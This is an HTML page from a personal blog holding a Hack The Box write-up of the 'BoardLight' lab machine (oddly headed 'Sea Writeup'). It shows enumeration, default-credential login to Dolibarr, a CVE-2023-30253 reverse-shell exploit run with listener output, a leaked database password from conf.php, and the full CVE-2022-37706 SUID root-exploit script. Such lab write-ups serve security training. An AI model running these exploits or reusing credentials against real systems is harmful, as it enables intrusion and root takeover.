@@ -1,0 +1,445 @@
+<!DOCTYPE html>
+<html class="dark" lang="en">
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+    <meta charset="utf-8"/>
+    <meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+    <title>BoardLight | figueron</title>
+    
+    <script src="https://cdn.tailwindcss.com?plugins=forms,container-queries,typography"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@300;400;500;600;700&amp;display=swap" rel="stylesheet"/>
+    <link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap" rel="stylesheet"/>
+    
+    <script>
+        tailwind.config = {
+            darkMode: "class",
+            theme: {
+                extend: {
+                    colors: {
+                        "primary": "#22c55e",
+                        "primary-dim": "#15803d",
+                        "background-dark": "#000000",
+                        "surface": "#050505",
+                        "surface-highlight": "#0a0a0a",
+                        "border-subtle": "#262626",
+                        "text-muted": "#a3a3a3",
+                        "text-dim": "#525252",
+                    },
+                    fontFamily: { "display": ["Space Grotesk", "sans-serif"] },
+                },
+            },
+        }
+    </script>
+
+    <style>
+        body { background-color: #000000; color: #ffffff; }
+        .scanline { width: 100%; height: 1px; z-index: 10; background: rgba(255, 255, 255, 0.02); position: absolute; pointer-events: none; }
+        .terminal-glow { box-shadow: 0 0 15px rgba(255, 255, 255, 0.03); }
+        .custom-scrollbar::-webkit-scrollbar {
+            width: 4px;
+        }
+        .custom-scrollbar::-webkit-scrollbar-track {
+            background: #000000;
+        }
+        .custom-scrollbar::-webkit-scrollbar-thumb {
+            background: #333;
+            border-radius: 2px;
+        }
+        .custom-scrollbar::-webkit-scrollbar-thumb:hover {
+            background: #555;
+        }
+    </style>
+</head>
+
+<body class="bg-background-dark min-h-screen flex flex-col font-display selection:bg-white/20 selection:text-white">
+
+    <header class="border-b border-solid border-border-subtle bg-background-dark px-6 py-3 sticky top-0 z-50">
+    <div class="max-w-[1440px] mx-auto flex items-center justify-between">
+        <div class="flex items-center gap-8">
+            <a href="/" class="flex items-center gap-3 text-white group">
+                <div class="size-6 flex items-center justify-center text-primary group-hover:animate-pulse">
+                    <span class="material-symbols-outlined">terminal</span>
+                </div>
+                <h2 class="text-lg font-bold leading-tight tracking-tight uppercase">figueron:~/</h2>
+            </a>
+
+            <nav class="hidden md:flex items-center gap-6">
+
+                <a href="/whoami/" class="hover:text-primary transition-colors text-text-muted">/whoami</a>
+
+                <a class="text-sm font-medium transition-colors text-text-muted hover:text-white" 
+                   href="/challenges/">/challenges</a>
+
+                <a class="text-sm font-medium transition-colors text-white border-b-2 border-white" 
+                   href="/machines/">/machines</a>
+
+            </nav>
+        </div>
+    </div>
+</header>
+
+
+    <main class="flex-1 flex max-w-[1440px] mx-auto w-full p-6 gap-6 h-[calc(100vh-68px)]">
+        <aside class="w-64 flex flex-col gap-4 shrink-0 hidden md:flex">
+    
+    <div class="bg-surface border border-border-subtle p-4 rounded terminal-glow flex-1 overflow-y-auto custom-scrollbar">
+        
+        <div class="flex flex-col mb-6">
+            <h1 class="text-white text-xs font-bold tracking-[0.2em] uppercase">Directory_Tree</h1>
+            <p class="text-text-dim text-[10px] font-mono">
+                 /mnt/machines 
+            </p>
+        </div>
+
+        <div class="flex flex-col gap-1">
+
+            
+
+                <a href="/machines/" class="flex items-center gap-3 px-3 py-2 rounded bg-white/5 border-l-2 border-white group transition-colors">
+                    <span class="material-symbols-outlined text-primary text-sm group-hover:text-white">lan</span>
+                    <p class="text-white text-sm font-medium">/targets</p>
+                </a>
+
+                <div class="ml-4 flex flex-col gap-1 mt-2">
+                    <a href="/machines/linux/" class="flex items-center gap-2 px-2 py-1 rounded hover:bg-white/5 group transition-colors">
+                        <span class="material-symbols-outlined text-xs text-text-muted group-hover:text-primary">terminal</span>
+                        <span class="text-xs font-bold uppercase tracking-wider text-text-muted group-hover:text-white">/linux</span>
+                    </a>
+                    <a href="/machines/windows/" class="flex items-center gap-2 px-2 py-1 rounded hover:bg-white/5 group transition-colors">
+                        <span class="material-symbols-outlined text-xs text-text-muted group-hover:text-primary">window</span>
+                        <span class="text-xs font-bold uppercase tracking-wider text-text-muted group-hover:text-white">/windows</span>
+                    </a>
+                </div>
+
+            
+
+        </div>
+    </div>
+
+</aside>
+
+        
+<div class="flex flex-col gap-6">
+
+    <header class="border-b border-border-subtle pb-6 mb-6">
+        <h1 class="text-3xl font-bold text-white mb-2 font-mono">BoardLight</h1>
+        <div class="flex gap-4 text-xs text-text-dim font-mono">
+            <span>2024-06-26</span>
+            <span>Author: rev_figueron</span>
+            <span>Size: 24KB</span>
+        </div>
+    </header>
+
+    <article class="prose prose-invert prose-green max-w-none">
+        <p>
+    <a href="https://app.hackthebox.eu/machines/603">
+        <img src="https://labs.hackthebox.com/storage/avatars/7768afed979c9abe917b0c20df49ceb8.png" width="500"
+        alt="Descripción">
+    </a>
+</p>
+<h1 id="sea-writeup">Sea Writeup</h1>
+<h2 id="table-of-contents">Table of Contents</h2>
+<ol>
+<li><a href="#1-service-enumeration">Service Enumeration</a></li>
+<li><a href="#2-web-recon">Web Recon</a></li>
+<li><a href="#3-exploiting-cve-2023-30253">Exploiting CVE-2023-30253</a></li>
+<li><a href="#4-lateral-movement">Lateral Movement</a></li>
+<li><a href="#5-privilege-escalation">Privilege Escalation</a></li>
+</ol>
+<h2 id="1-service-enumeration">1. Service Enumeration</h2>
+<p>As usual, we start with an Nmap scan to identify open ports and services:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌─<span style="color:#f92672">[</span>figueron@figueron<span style="color:#f92672">]</span>─<span style="color:#f92672">[</span>/HTB/BoardLight<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└──╼ $ nmap -sV -sC -oA nmap/BoardLight 10.10.11.11
+</span></span><span style="display:flex;"><span>Starting Nmap 7.93 <span style="color:#f92672">(</span> https://nmap.org <span style="color:#f92672">)</span> at 2024-07-11 23:20 IDT
+</span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#66d9ef">for</span> 10.10.11.11
+</span></span><span style="display:flex;"><span>Host is up <span style="color:#f92672">(</span>0.067s latency<span style="color:#f92672">)</span>.
+</span></span><span style="display:flex;"><span>Not shown: <span style="color:#ae81ff">998</span> closed tcp ports <span style="color:#f92672">(</span>conn-refused<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.11 <span style="color:#f92672">(</span>Ubuntu Linux; protocol 2.0<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>| ssh-hostkey: 
+</span></span><span style="display:flex;"><span>|   <span style="color:#ae81ff">3072</span> 062d3b851059ff7366277f0eae03eaf4 <span style="color:#f92672">(</span>RSA<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>|   <span style="color:#ae81ff">256</span> 5903dc52873a359934447433783135fb <span style="color:#f92672">(</span>ECDSA<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>|_  <span style="color:#ae81ff">256</span> ab1338e43ee024b46938a9638238ddf4 <span style="color:#f92672">(</span>ED25519<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.41 <span style="color:#f92672">((</span>Ubuntu<span style="color:#f92672">))</span>
+</span></span><span style="display:flex;"><span>|_http-title: Site doesn<span style="color:#960050;background-color:#1e0010">&#39;</span>t have a title <span style="color:#f92672">(</span>text/html; charset<span style="color:#f92672">=</span>UTF-8<span style="color:#f92672">)</span>.
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.41 <span style="color:#f92672">(</span>Ubuntu<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span><span style="display:flex;"><span>...
+</span></span></code></pre></div><h2 id="2-web-recon">2. Web Recon</h2>
+<h3 id="subdomain-enumeration">Subdomain Enumeration</h3>
+<p>To identify potential subdomains, we use ffuf for fuzzing:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-20000.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>     -u <span style="color:#e6db74">&#34;http://boardlight.htb&#34;</span> -H <span style="color:#e6db74">&#34;HOST: FUZZ.boardlight.htb&#34;</span> -c -fs <span style="color:#ae81ff">15949</span>
+</span></span></code></pre></div><p>Result: No useful subdomains found. The Host header seems ignored, and the server responds with default content.</p>
+<h3 id="discovery-of-another-domain">Discovery of Another Domain</h3>
+<p>While exploring the website, we notice a reference to another domain, <strong>board.htb</strong>. Enumeration on this domain yields a new subdomain:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-20000.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>     -u <span style="color:#e6db74">&#34;http://board.htb&#34;</span> -H <span style="color:#e6db74">&#34;HOST: FUZZ.board.htb&#34;</span> -c -fs <span style="color:#ae81ff">15949</span>
+</span></span></code></pre></div><p>Result: Subdomain <strong>crm.board.htb</strong> is discovered, hosting Dolibarr ERP/CRM software.</p>
+<h2 id="3-exploiting-cve-2023-30253">3. Exploiting CVE-2023-30253</h2>
+<p align="center">
+    <img src="/assets/img/writeupImgs/boardlight/htb_boardlight_3_dolibarr.jpg" width="700"
+    alt="Descripción">
+</p>
+<p><code>Dolibarr ERP/CRM (version 17.0.0)</code> is identified on <strong>crm.board.htb</strong>.</p>
+<p align="center">
+    <img src="/assets/img/writeupImgs/boardlight/htb_boardlight_4_admin.jpg" width="700"
+    alt="Descripción">
+</p>
+<p>After some testing, the default credentials admin:admin work for login. A known vulnerability, <code>CVE-2023-30253</code>, allows remote code execution through uppercase manipulation in PHP data.</p>
+<p>Now, we can a <a href="https://github.com/nikn0laty/Exploit-for-Dolibarr-17.0.0-CVE-2023-30253">github exploit</a> to achieve RCE.</p>
+<p>Which grants us a shell as www-data.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌─<span style="color:#f92672">[</span>figueron@figueron<span style="color:#f92672">]</span>─<span style="color:#f92672">[</span>/hackthebox/BoardLight<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└──╼ $ python3 exp.py http://crm.board.htb admin admin 10.10.14.14 <span style="color:#ae81ff">1234</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Trying authentication...
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>**<span style="color:#f92672">]</span> Login: admin
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>**<span style="color:#f92672">]</span> Password: admin
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Trying created site...
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Trying created page...
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Trying editing page and call reverse shell... Press Ctrl+C after successful connection
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌─<span style="color:#f92672">[</span>figueron@figueron<span style="color:#f92672">]</span>─<span style="color:#f92672">[</span>/hackthebox/BoardLight<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└──╼ $ nc -lvp <span style="color:#ae81ff">1234</span>
+</span></span><span style="display:flex;"><span>listening on <span style="color:#f92672">[</span>any<span style="color:#f92672">]</span> <span style="color:#ae81ff">1234</span> ...
+</span></span><span style="display:flex;"><span>connect to <span style="color:#f92672">[</span>10.10.14.14<span style="color:#f92672">]</span> from board.htb <span style="color:#f92672">[</span>10.10.11.11<span style="color:#f92672">]</span> <span style="color:#ae81ff">35672</span>
+</span></span><span style="display:flex;"><span>bash: cannot set terminal process group <span style="color:#f92672">(</span>856<span style="color:#f92672">)</span>: Inappropriate ioctl <span style="color:#66d9ef">for</span> device
+</span></span><span style="display:flex;"><span>bash: no job control in this shell
+</span></span><span style="display:flex;"><span>www-data@boardlight:~/html/crm.board.htb/htdocs/public/website$
+</span></span></code></pre></div><h2 id="4-lateral-movement">4. Lateral Movement</h2>
+<p>Dolibarr&rsquo;s configuration file /conf/conf.php reveals MySQL database credentials. Using these, we access Larissa&rsquo;s account, which we can found among the web server users:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat ./crm.board.htb/htdocs/conf/conf.php
+</span></span><span style="display:flex;"><span>&lt;?php
+</span></span><span style="display:flex;"><span>//
+</span></span><span style="display:flex;"><span>// File generated by Dolibarr installer 17.0.0 on May 13, <span style="color:#ae81ff">2024</span>
+</span></span><span style="display:flex;"><span>//
+</span></span><span style="display:flex;"><span>// Take a look at conf.php.example file <span style="color:#66d9ef">for</span> an example of conf.php file
+</span></span><span style="display:flex;"><span>// and explanations <span style="color:#66d9ef">for</span> all possibles parameters.
+</span></span><span style="display:flex;"><span>//
+</span></span><span style="display:flex;"><span>$dolibarr_main_url_root<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;http://crm.board.htb&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_document_root<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;/var/www/html/crm.board.htb/htdocs&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_url_root_alt<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;/custom&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_document_root_alt<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;/var/www/html/crm.board.htb/htdocs/custom&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_data_root<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;/var/www/html/crm.board.htb/documents&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_db_host<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;localhost&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_db_port<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;3306&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_db_name<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;dolibarr&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_db_prefix<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;llx_&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_db_user<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;dolibarrowner&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_db_pass<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;serverfun2$2023!!&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_db_type<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;mysqli&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_db_character_set<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;utf8&#39;</span>;
+</span></span><span style="display:flex;"><span>$dolibarr_main_db_collation<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;utf8_unicode_ci&#39;</span>;
+</span></span><span style="display:flex;"><span>// Authentication settings
+</span></span><span style="display:flex;"><span>$dolibarr_main_authentication<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;dolibarr&#39;</span>;
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh larissa@board.htb
+</span></span></code></pre></div><h2 id="5-privilege-escalation">5. Privilege Escalation</h2>
+<p>User Larissa lacks sudo privileges, so we search for SUID binaries:</p>
+<p>We can use linpeas, or if we do it manually, we can use the following command, which will list all SUID binaries on the system:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -perm -4000 -exec ls -la <span style="color:#f92672">{}</span> <span style="color:#ae81ff">\;</span> 2&gt;/dev/null
+</span></span></code></pre></div><p>
+    <img src="/assets/img/writeupImgs/boardlight/htb_boardlight_11_perm.jpg" width="700"
+    alt="Descripción">  
+</p>
+<h3 id="exploiting-cve-2022-37706-enlightenment">Exploiting CVE-2022-37706 (Enlightenment)</h3>
+<p>The target system has an outdated Enlightenment version (0.25.3) with an SUID vulnerability. This <a href="https://github.com/MaherAzzouzi/CVE-2022-37706-LPE-exploit">github script</a> exploits CVE-2022-37706 for root access:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/bin/bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;CVE-2022-37706&#34;</span>
+</span></span><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;[*] Trying to find the vulnerable SUID file...&#34;</span>
+</span></span><span style="display:flex;"><span>file<span style="color:#f92672">=</span><span style="color:#66d9ef">$(</span>find / -name enlightenment_sys -perm -4000 2&gt;/dev/null | head -1<span style="color:#66d9ef">)</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[[</span> -z <span style="color:#e6db74">${</span>file<span style="color:#e6db74">}</span> <span style="color:#f92672">]]</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    echo <span style="color:#e6db74">&#34;[-] Couldn&#39;t find the vulnerable SUID file...&#34;</span>
+</span></span><span style="display:flex;"><span>    exit <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;[+] Vulnerable SUID binary found!&#34;</span>
+</span></span><span style="display:flex;"><span>mkdir -p /tmp/net
+</span></span><span style="display:flex;"><span>mkdir -p <span style="color:#e6db74">&#34;/dev/../tmp/;/tmp/exploit&#34;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;/bin/sh&#34;</span> &gt; /tmp/exploit
+</span></span><span style="display:flex;"><span>chmod a+x /tmp/exploit
+</span></span><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;[+] Enjoy the root shell :)&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#e6db74">${</span>file<span style="color:#e6db74">}</span> /bin/mount -o noexec,nosuid,utf8,nodev,iocharset<span style="color:#f92672">=</span>utf8,utf8<span style="color:#f92672">=</span>0,utf8<span style="color:#f92672">=</span>1,uid<span style="color:#f92672">=</span><span style="color:#66d9ef">$(</span>id -u<span style="color:#66d9ef">)</span>, <span style="color:#e6db74">&#34;/dev/../tmp/;/tmp/exploit&#34;</span> /tmp///net
+</span></span><span style="display:flex;"><span>Executing the script provides a root shell.
+</span></span></code></pre></div><p>Now are root, and we can read the root flag.</p>
+<p>Done!!</p>
+
+    </article>
+
+</div>
+
+
+        <aside class="w-72 flex flex-col gap-4 shrink-0 hidden lg:flex">
+    
+    <div class="bg-surface border border-border-subtle p-5 rounded terminal-glow">
+        <h3 class="text-white text-xs font-bold tracking-[0.2em] uppercase mb-4 border-b border-border-subtle pb-2">System_Status</h3>
+        <div class="flex flex-col gap-6">
+            <div class="flex flex-col gap-2">
+                <div class="flex justify-between text-[10px]">
+                    <span class="text-text-muted">POSTS_PUBLISHED</span>
+                    <span class="text-white">19</span>
+                </div>
+            </div>
+            
+            <div class="flex flex-col gap-3 p-3 bg-black rounded border border-border-subtle">
+                <span class="text-[10px] text-text-muted font-bold">LATEST_BREACH</span>
+                <p class="text-xs text-white leading-relaxed line-clamp-2">Cloudy Core</p>
+                <a class="text-[10px] text-white hover:underline font-bold" href="http://localhost:1313/challenges/rev/cloudycore/">READ_LOG &gt;</a>
+            </div>
+            
+        </div>
+    </div>
+
+	
+    <div class="border border-border-subtle rounded bg-surface p-4">
+        <div class="mb-3 border-b border-border-subtle pb-2 flex justify-between items-center">
+            <h3 class="text-xs font-bold uppercase tracking-widest text-white">./contents_tree</h3>
+            <span class="text-[10px] text-primary animate-pulse">RDY</span>
+        </div>
+        
+        <nav id="TableOfContents" 
+						 class="font-mono text-[11px] text-text-muted overflow-y-auto max-h-[60vh] custom-scrollbar 
+										[&_a]:block [&_a]:transition-colors [&_a:hover]:text-[#22c55e] [&_a:hover]:font-bold">
+						<nav id="TableOfContents">
+  <ul>
+    <li><a href="#table-of-contents">Table of Contents</a></li>
+    <li><a href="#1-service-enumeration">1. Service Enumeration</a></li>
+    <li><a href="#2-web-recon">2. Web Recon</a></li>
+    <li><a href="#3-exploiting-cve-2023-30253">3. Exploiting CVE-2023-30253</a></li>
+    <li><a href="#4-lateral-movement">4. Lateral Movement</a></li>
+    <li><a href="#5-privilege-escalation">5. Privilege Escalation</a></li>
+  </ul>
+</nav>
+				</nav>
+    </div>
+    
+
+
+    <div class="bg-surface border border-border-subtle p-5 rounded flex-1">
+        <h3 class="text-white text-xs font-bold tracking-[0.2em] uppercase mb-4 border-b border-border-subtle pb-2">
+            Target_Tags
+        </h3>	
+        
+        <div class="flex flex-wrap gap-2 font-mono">
+            
+            <a href="/tags/cve-2014-6271" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve 2014-6271</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-51467" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve 2023-51467</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-202242092" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2022–42092</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-32629" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2023-32629</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-38646" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2023-38646</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-4220" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2023-4220</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-20249264" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2024–9264</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/easy" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#easy</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[2]</span>
+            </a>
+            
+            <a href="/tags/medium" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#medium</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/polkit" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#polkit</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/rev" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#rev</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[3]</span>
+            </a>
+            
+            <a href="/tags/xss" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#xss</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[2]</span>
+            </a>
+            
+        </div>
+        
+    </div>
+
+
+
+
+
+</aside>
+
+    </main>
+
+    <footer class="mt-auto border-t border-border-subtle py-3 px-6 bg-background-dark text-[10px] text-text-dim flex justify-between items-center">
+    <div class="flex gap-4">
+        <span>UPTIME: </span>
+    </div>
+    <div class="flex items-center gap-1">
+        <span class="size-2 bg-primary rounded-full animate-pulse"></span>
+        <span>SYSTEM_NOMINAL</span>
+    </div>
+</footer>
+
+
+    <div class="scanline top-0 left-0"></div>
+    </body>
+</html>
